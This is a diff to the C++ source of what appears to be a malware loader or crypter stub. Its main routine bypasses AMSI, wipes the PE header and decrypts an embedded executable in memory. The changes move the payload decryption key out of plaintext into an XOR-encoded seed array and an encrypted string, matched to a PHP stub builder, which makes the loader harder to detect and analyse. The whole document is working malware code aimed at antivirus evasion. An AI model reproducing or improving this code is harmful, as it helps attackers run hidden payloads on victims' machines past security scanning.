@@ -14,7 +14,6 @@
 #include <setjmp.h>
 #include <winternl.h>
 
-#define DECRYPTION_KEY "DECRYPTION_KEY_PLACEHOLDER"
 
 #define _DEBUG
 
@@ -41,6 +40,7 @@ struct EncryptedStrings {
     const std::string AMSI_SCAN_BUFFER = "ENCRYPTED_AMSI_SCAN_BUFFER";
     const std::string AUTHENTICATION = "ENCRYPTED_AUTHENTICATION";
     const std::string BUILD_ID = "ENCRYPTED_BUILD_ID";
+    const std::string DECRYPTION_KEY = "ENCRYPTED_DECRYPTION_KEY";
 };
 static EncryptedStrings ES;
 
@@ -133,8 +133,21 @@ static void Box(const char* title, const char* text) {
 // ---------------------------------------------------------------------------
 // decrypt helpers
 // ---------------------------------------------------------------------------
-std::string DecryptString(const std::string& encrypted) {
-    std::string key = DECRYPTION_KEY;
+// 32 raw bytes, no text. Must match $seedKey in stub-builder.php and exe_loader.cpp.
+static const unsigned char kSeedBytes[32] = {
+    0xF7, 0x8A, 0xDA, 0x33, 0xE5, 0x2A, 0x6D, 0xE1,
+    0xFE, 0x9C, 0xB9, 0x11, 0x7F, 0x56, 0x41, 0x51,
+    0x73, 0xDB, 0x22, 0x00, 0x03, 0x48, 0x32, 0xC3,
+    0xCD, 0x33, 0x50, 0xF7, 0xEE, 0x84, 0xE0, 0x3A
+};
+
+static const std::string& SeedKey() {
+    static const std::string seed((const char*)kSeedBytes, sizeof(kSeedBytes));
+    return seed;
+}
+
+std::string DecryptString(const std::string& encrypted, const std::string& key) {
+    if (key.empty()) return std::string();
     std::string decrypted;
     decrypted.reserve(encrypted.size() / 4);
 
@@ -158,8 +171,9 @@ std::string DecryptString(const std::string& encrypted) {
                 continue;
             }
             unsigned char byte = (unsigned char)((hi << 4) | lo);
-            if (byte == 0) byte = 1;                       // PHP stores value+1
-            unsigned char plain = (unsigned char)((byte - 1) ^ (unsigned char)key[decrypted.size() % key.size()]);
+            // PHP stores (plain ^ key) + 1 wrapping at 256, so 0x00 means 0xFF
+            unsigned char xored = byte ? (unsigned char)(byte - 1) : (unsigned char)0xFF;
+            unsigned char plain = (unsigned char)(xored ^ (unsigned char)key[decrypted.size() % key.size()]);
             decrypted.push_back((char)plain);
             i += 4;
         } else {
@@ -168,6 +182,16 @@ std::string DecryptString(const std::string& encrypted) {
         }
     }
     return decrypted;
+}
+
+std::string DecryptString(const std::string& encrypted) {
+    return DecryptString(encrypted, SeedKey());
+}
+
+// wide view of an encrypted string; every literal here is ASCII, so a byte copy widens exactly
+std::wstring W(const std::string& encrypted) {
+    std::string plain = DecryptString(encrypted);
+    return std::wstring(plain.begin(), plain.end());
 }
 
 std::vector<uint8_t> DecryptExeData(const std::vector<uint8_t>& encryptedData, const std::string& key) {
@@ -1160,7 +1184,7 @@ int main(int argc, char* argv[]) {
     BypassAMSI();
     wipe_pe_header();
 
-    std::string key = DECRYPTION_KEY;
+    std::string key = DecryptString(ES.DECRYPTION_KEY);
     std::vector<uint8_t> plain = DecryptExeData(embedded_exe_data, key);
     Trace("[trace] payload decrypted in memory: %lu bytes", (unsigned long)plain.size());
 
